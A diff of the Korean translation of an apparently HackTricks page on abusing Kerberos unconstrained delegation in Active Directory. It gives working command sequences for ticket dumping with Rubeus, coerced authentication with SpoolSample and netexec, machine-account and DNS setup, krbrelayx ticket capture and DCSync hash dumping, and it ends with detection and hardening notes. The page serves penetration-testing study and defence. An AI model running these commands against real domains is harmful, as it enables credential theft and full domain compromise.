@@ -1,14 +1,14 @@
-# Unconstrained Delegation
+# <span class="translation-source-anchor" id="unconstrained-delegation"></span>무제약 위임
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Unconstrained delegation
+## <span class="translation-source-anchor" id="unconstrained-delegation-1"></span>제약 없는 위임
 
-도메인 관리자가 도메인 내의 모든 **Computer**에 설정할 수 있는 기능입니다. 그러면 **user가 Computer에 로그인할 때마다** 해당 user의 **TGT 사본이 DC가 제공하는 TGS에 포함되어 전송되고 LSASS 메모리에 저장됩니다**. 따라서 해당 머신에서 Administrator 권한이 있으면 **티켓을 덤프하고 모든 머신에서 user를 가장할 수 있습니다**.
+도메인 관리자는 도메인 내의 모든 **컴퓨터**에 이 기능을 설정할 수 있습니다. 그러면 **사용자가 로그인할** 때마다 해당 사용자의 **TGT 사본**이 DC가 제공하는 **TGS에 포함되어 전송되고** **LSASS 메모리에 저장됩니다**. 따라서 해당 컴퓨터에 관리자 권한이 있으면 **티켓을 덤프하고 사용자를 가장**하여 어떤 컴퓨터에서든 활동할 수 있습니다.
 
-따라서 "Unconstrained Delegation" 기능이 활성화된 Computer에 도메인 관리자가 로그인하고, 해당 머신에서 로컬 admin 권한이 있다면 티켓을 덤프하고 어디서든 도메인 관리자를 가장할 수 있습니다(domain privesc).
+따라서 도메인 관리자가 "제약 없는 위임" 기능이 활성화된 컴퓨터에 로그인하고 해당 컴퓨터에서 로컬 관리자 권한을 가지고 있다면, 티켓을 덤프하고 도메인 관리자를 어디서든 가장할 수 있습니다(도메인 권한 상승).
 
-[userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) 속성에 [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>)이 포함되어 있는지 확인하면 **이 속성이 설정된 Computer 객체를 찾을 수 있습니다**. LDAP 필터 ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’를 사용하면 되며, powerview도 이 방법을 사용합니다:
+[userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) 특성에 [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>)이 포함되어 있는지 확인하여 이 특성을 가진 **컴퓨터 개체를 찾을** 수 있습니다. ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’ LDAP 필터로 확인할 수 있으며, powerview도 이 방법을 사용합니다:
 
 ```bash
 # List unconstrained computers
@@ -32,41 +32,41 @@ Rubeus.exe dump
 Rubeus.exe monitor /interval:10 [/filteruser:<username>] #Check every 10s for new TGTs
 ```
 
-Administrator(또는 피해 사용자)의 ticket을 **Mimikatz** 또는 **Pass the Ticket**을 위한 [**Rubeus**](pass-the-ticket.md)로 메모리에 로드합니다.\
-자세한 내용: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
-[**ired.team에서 Unconstrained delegation에 관한 자세한 정보 확인하기.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
+**Mimikatz** 또는 **Rubeus를 이용한** [**티켓 전달**](pass-the-ticket.md).\
+자세한 정보: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
+[**ired.team에서 제약 없는 위임에 대해 자세히 알아보세요.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
 
-### **강제 인증**
+### <span class="translation-source-anchor" id="force-authentication"></span>**강제 인증**
 
-공격자가 **"Unconstrained Delegation"이 허용된 컴퓨터를 장악**할 수 있다면, **Print server**를 **속여** 해당 컴퓨터에 **자동으로 로그인하게** 하고 서버 메모리에 TGT를 저장할 수 있습니다.\
-그러면 공격자는 **Pass the Ticket 공격을 수행해** Print server 컴퓨터 계정을 가장할 수 있습니다.
+공격자가 **"제약 없는 위임"이 허용된 컴퓨터를 침해할** 수 있다면, **속여서** **인쇄 서버**가 해당 컴퓨터에 **자동으로 로그인하도록** 만들고 서버 메모리에 **TGT를 저장하게** 할 수 있습니다.\
+그런 다음 공격자는 **티켓 전달 공격을 수행해** 인쇄 서버 컴퓨터 계정의 사용자를 가장할 수 있습니다.
 
-print server가 원하는 컴퓨터에 로그인하게 하려면 [**SpoolSample**](https://github.com/leechristensen/SpoolSample)을 사용할 수 있습니다:
+인쇄 서버가 임의의 컴퓨터에 로그인하도록 하려면 [**SpoolSample**](https://github.com/leechristensen/SpoolSample)을 사용할 수 있습니다:
 
 ```bash
 .\SpoolSample.exe <printmachine> <unconstrinedmachine>
 ```
 
-TGT가 도메인 컨트롤러에서 온 것이라면 [**DCSync attack**](acl-persistence-abuse/index.html#dcsync)을 수행해 DC의 모든 해시를 얻을 수 있습니다.\
-[**이 공격에 대한 자세한 정보는 ired.team에서 확인하세요.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
+TGT가 도메인 컨트롤러에서 온 것이라면 [**DCSync 공격**](acl-persistence-abuse/index.html#dcsync)을 수행해 DC의 모든 해시를 얻을 수 있습니다.\
+[**ired.team에서 이 공격에 대해 자세히 알아보세요.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
 
-여기서 **인증을 강제하는** 다른 방법을 확인하세요:
+다음은 **인증을 강제하는** 다른 방법입니다:
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-피해자가 **Kerberos**를 사용해 unconstrained-delegation 호스트에 인증하도록 만드는 다른 강제 인증 수단도 사용할 수 있습니다. 최신 환경에서는 접근 가능한 RPC 인터페이스에 따라 기존 PrinterBug 흐름 대신 **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** 또는 **WebClient/WebDAV** 기반 강제 인증을 사용하는 경우가 많습니다.
+피해자가 **Kerberos**를 사용해 제약 없는 위임 호스트에 인증하도록 만드는 다른 강제 인증 수단도 모두 사용할 수 있습니다. 최신 환경에서는 접근 가능한 RPC 인터페이스에 따라 기존 PrinterBug 방식을 **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** 또는 **WebClient/WebDAV** 기반 강제 인증 방식으로 대체하는 경우가 많습니다.
 
-### unconstrained delegation이 설정된 사용자/service account 악용
+### <span class="translation-source-anchor" id="abusing-a-userservice-account-with-unconstrained-delegation"></span>제약 없는 위임이 설정된 사용자/서비스 계정 악용
 
-Unconstrained delegation은 **컴퓨터 객체에만 국한되지 않습니다**. **사용자/service account**에도 `TRUSTED_FOR_DELEGATION`을 설정할 수 있습니다. 이 경우 실질적인 요건은 해당 계정이 **소유한 SPN**에 대한 Kerberos 서비스 티켓을 받아야 한다는 것입니다.
+제약 없는 위임은 **컴퓨터 개체에만 국한되지 않습니다**. **사용자/서비스 계정**에도 `TRUSTED_FOR_DELEGATION`을 설정할 수 있습니다. 이 경우 실제로 필요한 것은 해당 계정이 **자신이 소유한 SPN**에 대한 Kerberos 서비스 티켓을 받는 것입니다.
 
-이로 인해 매우 흔한 공격 경로 두 가지가 생깁니다.
+이로 인해 매우 흔한 공격 경로 두 가지가 생깁니다:
 
-1. unconstrained-delegation **사용자 계정**의 비밀번호/hash를 탈취한 다음, 동일한 계정에 **SPN을 추가**합니다.
-2. 계정에 이미 하나 이상의 SPN이 있지만 그중 하나가 **오래되었거나 폐기된 호스트 이름**을 가리키는 경우, 누락된 **DNS A 레코드**를 다시 만들기만 하면 SPN 구성을 수정하지 않고도 인증 흐름을 가로챌 수 있습니다.<sup>[[8]](#references)</sup>
+1. 제약 없는 위임이 설정된 **사용자 계정**의 암호/해시를 탈취한 다음, 같은 계정에 **SPN을 추가**합니다.
+2. 계정에 이미 하나 이상의 SPN이 있지만 그중 하나가 **오래되었거나 폐기된 호스트 이름**을 가리키는 경우, 누락된 **DNS A 레코드**를 다시 만들기만 해도 SPN 집합을 수정하지 않고 인증 흐름을 가로챌 수 있습니다.<sup>[[8]](#references)</sup>
 
 최소한의 Linux 흐름:
 
@@ -96,26 +96,26 @@ KRB5CCNAME=DC1\\$@<DOMAIN_FQDN>_krbtgt@<DOMAIN_FQDN>.ccache \
   secretsdump.py -k -no-pass -just-dc <DOMAIN_FQDN>/ -dc-ip <DC_IP>
 ```
 
-메모:
+Notes:
 
-- 이는 unconstrained principal이 **service account**이고, 도메인에 가입된 호스트에서 code execution 권한은 없고 자격 증명만 보유한 경우 특히 유용합니다.
-- 대상 사용자에게 이미 **stale SPN**이 있다면, AD에 새 SPN을 기록하는 것보다 해당 **DNS record**를 다시 만드는 편이 덜 눈에 띌 수 있습니다.
-- 최근 Linux 중심 tradecraft에서는 `addspn.py`, `dnstool.py`, `krbrelayx.py`와 하나의 coercion primitive를 사용합니다. 전체 공격 체인을 완성하는 데 Windows 호스트를 건드릴 필요는 없습니다.
+- 제약 없는 위임이 설정된 주체가 **서비스 계정**이고, 도메인에 가입된 호스트에서 코드를 실행할 수는 없으며 해당 계정의 자격 증명만 있는 경우 특히 유용합니다.
+- 대상 사용자에게 이미 **오래된 SPN**이 있다면, 해당 **DNS 레코드**를 다시 만드는 편이 AD에 새 SPN을 기록하는 것보다 탐지될 가능성이 낮을 수 있습니다.
+- 최근 Linux 중심 공격 기법에서는 `addspn.py`, `dnstool.py`, `krbrelayx.py`와 인증 강제 기법 하나를 사용합니다. 이 공격 흐름을 완성하기 위해 Windows 호스트를 건드릴 필요는 없습니다.
 
-### 공격자가 생성한 컴퓨터로 Unconstrained Delegation 악용하기
+### <span class="translation-source-anchor" id="abusing-unconstrained-delegation-with-an-attacker-created-computer"></span>공격자가 만든 컴퓨터를 이용한 제약 없는 위임 악용
 
-최신 도메인에서는 `MachineAccountQuota > 0`인 경우가 많습니다(기본값 10). 따라서 인증된 principal은 누구나 최대 N개의 컴퓨터 객체를 만들 수 있습니다. 여기에 `SeEnableDelegationPrivilege` token privilege(또는 이에 상응하는 권한)도 있다면, 새로 생성한 컴퓨터를 unconstrained delegation을 신뢰하도록 설정하고 권한이 높은 시스템에서 들어오는 TGT를 수집할 수 있습니다.<sup>[[1]](#references)</sup>
+최신 도메인에는 대개 `MachineAccountQuota > 0`(기본값 10)이 설정되어 있어, 인증된 모든 주체가 최대 N개의 컴퓨터 개체를 만들 수 있습니다. 또한 `SeEnableDelegationPrivilege` 토큰 권한(또는 이에 상응하는 권한)이 있으면, 새로 만든 컴퓨터를 제약 없는 위임을 신뢰하도록 설정해 권한이 높은 시스템에서 들어오는 TGT를 수집할 수 있습니다.<sup>[[1]](#references)</sup>
 
 상위 수준의 흐름:
 
-1) 자신이 제어하는 컴퓨터를 생성합니다.
+1) 제어할 수 있는 컴퓨터 만들기
 
 ```bash
 # Impacket addcomputer.py (any authenticated user if MachineAccountQuota > 0)
 addcomputer.py -computer-name <FAKEHOST> -computer-pass '<Strong.Passw0rd>' -dc-ip <DC_IP> <DOMAIN>/<USER>:'<PASS>'
 ```
 
-2) 도메인 내에서 가짜 호스트 이름을 확인할 수 있도록 설정하기
+2) 가짜 호스트 이름을 도메인 내부에서 확인할 수 있도록 설정하기
 
 ```bash
 # krbrelayx dnstool.py - add an A record for the host FQDN to point to your listener IP
@@ -124,7 +124,7 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
   -dns-ip <DC_IP> <DC_FQDN>
 ```
 
-3) 공격자가 제어하는 컴퓨터에서 Unconstrained Delegation 활성화
+3) 공격자가 제어하는 컴퓨터에서 제약 없는 위임 활성화하기
 
 ```bash
 # Requires SeEnableDelegationPrivilege (commonly held by domain admins or delegated admins)
@@ -132,9 +132,9 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
 bloodyAD -d <DOMAIN_FQDN> -u <USER> -p '<PASS>' --host <DC_FQDN> add uac '<FAKEHOST>$' -f TRUSTED_FOR_DELEGATION
 ```
 
-작동하는 이유: unconstrained delegation을 사용하면 delegation이 활성화된 컴퓨터의 LSA가 들어오는 TGT를 캐시합니다. DC나 privileged server가 가짜 호스트에 인증하도록 속이면 해당 컴퓨터의 TGT가 저장되며 내보낼 수 있습니다.
+작동 원리: 제약 없는 위임이 설정된 컴퓨터의 LSA는 들어오는 TGT를 캐시합니다. DC나 권한이 높은 서버가 가짜 호스트에 인증하도록 유도하면 해당 컴퓨터 계정의 TGT가 저장되고 내보낼 수 있습니다.
 
-4) krbrelayx를 export mode로 시작하고 Kerberos 자료를 준비합니다.
+4) 내보내기 모드로 krbrelayx를 시작하고 Kerberos 자료 준비하기
 
 ```bash
 # Older labs often use RC4/NT hashes, but modern domains frequently negotiate AES for machine accounts.
@@ -145,7 +145,7 @@ python3 krbrelayx.py --aesKey <AES256_KEY> -dc-ip <DC_IP>
 python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SALT>' -dc-ip <DC_IP>
 ```
 
-5) DC/서버가 가짜 호스트에 인증하도록 강제하기
+5) DC/서버가 가짜 호스트에 인증하도록 유도하기
 
 ```bash
 # netexec (CME fork) coerce_plus module supports multiple coercion vectors
@@ -153,14 +153,14 @@ python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SA
 netexec smb <DC_FQDN> -u '<FAKEHOST>$' -p '<Strong.Passw0rd>' -M coerce_plus -o LISTENER=<FAKEHOST>.<DOMAIN_FQDN> METHOD=PrinterBug
 ```
 
-krbrelayx는 머신이 인증할 때 ccache 파일을 저장합니다. 예를 들면:
+컴퓨터가 인증하면 krbrelayx가 ccache 파일을 저장합니다. 예:
 
 ```
 Got ticket for DC1$@DOMAIN.TLD [krbtgt@DOMAIN.TLD]
 Saving ticket in DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache
 ```
 
-6) 캡처한 DC 머신 TGT를 사용해 DCSync 수행
+6) 캡처한 DC 컴퓨터 계정의 TGT를 사용해 DCSync 수행하기
 
 ```bash
 # Create a krb5.conf for the realm (netexec helper)
@@ -178,36 +178,36 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
 
 참고 사항 및 요구 사항:
 
-- `MachineAccountQuota > 0`이면 권한이 없는 사용자도 computer를 생성할 수 있습니다. 그렇지 않으면 명시적인 권한이 필요합니다.
-- computer에 `TRUSTED_FOR_DELEGATION`을 설정하려면 `SeEnableDelegationPrivilege`(또는 domain admin)가 필요합니다.
-- DC가 FQDN으로 fake host에 연결할 수 있도록 fake host로 이름이 해석되는지(DNS A record) 확인합니다.
-- Coercion에는 사용 가능한 vector(PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN 등)가 필요합니다. 가능하다면 DC에서 이러한 기능을 비활성화합니다.
-- victim 계정에 **"Account is sensitive and cannot be delegated"**가 설정되어 있거나 **Protected Users**의 구성원이라면, forwarded TGT가 service ticket에 포함되지 않으므로 이 chain으로 재사용 가능한 TGT를 얻을 수 없습니다.<sup>[[9]](#references)</sup>
-- 인증하는 client/server에서 **Credential Guard**가 활성화되어 있으면 Windows가 **Kerberos unconstrained delegation**을 차단합니다. 따라서 operator 관점에서 정상적인 coercion 경로도 실패할 수 있습니다.
+- `MachineAccountQuota > 0`를 사용하면 권한이 없는 사용자도 컴퓨터를 만들 수 있습니다. 그렇지 않으면 명시적인 권한이 필요합니다.
+- 컴퓨터에 `TRUSTED_FOR_DELEGATION`을 설정하려면 `SeEnableDelegationPrivilege`(또는 도메인 관리자 권한)가 필요합니다.
+- DC가 FQDN으로 가짜 호스트에 연결할 수 있도록 이름 확인(DNS A 레코드)을 설정하세요.
+- 인증을 강제하려면 사용할 수 있는 벡터(PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN 등)가 필요합니다. 가능하다면 DC에서 이를 비활성화하세요.
+- 피해자 계정에 **"계정이 민감한 계정이며 위임할 수 없음"** 으로 표시되어 있거나 **Protected Users**의 구성원인 경우, 전달된 TGT가 서비스 티켓에 포함되지 않으므로 이 공격 체인으로 재사용 가능한 TGT를 얻을 수 없습니다.<sup>[[9]](#references)</sup>
+- 인증 클라이언트/서버에서 **Credential Guard**가 활성화되어 있으면 Windows는 **Kerberos 비제한 위임**을 차단하며, 이로 인해 운영자 관점에서 유효한 강제 유도 경로가 실패할 수 있습니다.
 
-탐지 및 hardening 아이디어:
+탐지 및 보안 강화 방안:
 
-- UAC `TRUSTED_FOR_DELEGATION`이 설정된 경우 Event ID 4741(computer account 생성) 및 4742/4738(computer/user account 변경)에 alert를 설정합니다.
-- domain zone에서 비정상적인 DNS A-record 추가를 모니터링합니다.
-- 예상치 못한 host에서 4768/4769가 급증하거나 DC가 non-DC host에 인증하는 상황을 감시합니다.
-- `SeEnableDelegationPrivilege`를 최소한의 계정에만 허용하고, 가능한 경우 `MachineAccountQuota=0`으로 설정하며, DC에서 Print Spooler를 비활성화합니다. LDAP signing 및 channel binding을 적용합니다.
+- UAC에서 `TRUSTED_FOR_DELEGATION`이 설정된 경우, 이벤트 ID 4741(컴퓨터 계정 생성) 및 4742/4738(컴퓨터/사용자 계정 변경)에 대한 경고를 설정합니다.
+- 도메인 영역에서 비정상적인 DNS A 레코드 추가를 모니터링합니다.
+- 예상치 못한 호스트에서 4768/4769 이벤트가 급증하거나, DC가 아닌 호스트에 대해 DC 인증이 발생하는지 살펴봅니다.
+- `SeEnableDelegationPrivilege`를 최소한의 사용자에게만 제한하고, 가능한 경우 `MachineAccountQuota=0`으로 설정하며, DC에서 Print Spooler를 비활성화합니다. LDAP 서명 및 채널 바인딩을 적용합니다.
 
-### Mitigation
+### <span class="translation-source-anchor" id="mitigation"></span>완화
 
-- DA/Admin 로그인을 특정 service로 제한합니다.
-- 권한이 있는 계정에 "Account is sensitive and cannot be delegated"를 설정합니다.
+- DA/Admin 로그인을 특정 서비스로 제한합니다.
+- 권한이 높은 계정에 "계정이 민감한 계정이며 위임할 수 없음"을 설정합니다.
 
 ## <span class="translation-source-anchor" id="references"></span>참고 자료
 
-- [1] [HTB: Delegate — SYSVOL 자격 증명 → Targeted Kerberoast → Unconstrained Delegation → DA 권한으로 DCSync](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [1] [HTB: Delegate — SYSVOL 자격 증명 → 표적 Kerberoast → 비제한 위임 → DCSync로 DA 획득](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 - [2] [harmj0y – S4U2Pwnage](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)
-- [3] [ired.team – unrestricted delegation을 통한 domain 침해](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
+- [3] [ired.team – 무제한 위임을 통한 도메인 침해](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
 - [4] [krbrelayx](https://github.com/dirkjanm/krbrelayx)
 - [5] [Impacket addcomputer.py](https://github.com/fortra/impacket)
 - [6] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
-- [7] [netexec (CME fork)](https://github.com/Pennyw0rth/NetExec)
-- [8] [Praetorian – Active Directory의 Unconstrained Delegation](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
-- [9] [Microsoft Learn – Protected Users Security Group](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
-- [10] [ired.team – DC print server 및 Kerberos delegation을 통한 domain 침해](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
+- [7] [netexec (CME 포크)](https://github.com/Pennyw0rth/NetExec)
+- [8] [Praetorian – Active Directory의 비제한 위임](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
+- [9] [Microsoft Learn – Protected Users 보안 그룹](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
+- [10] [ired.team – DC 프린트 서버 및 Kerberos 위임을 통한 도메인 침해](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
 
 {{#include ../../banners/hacktricks-training.md}}
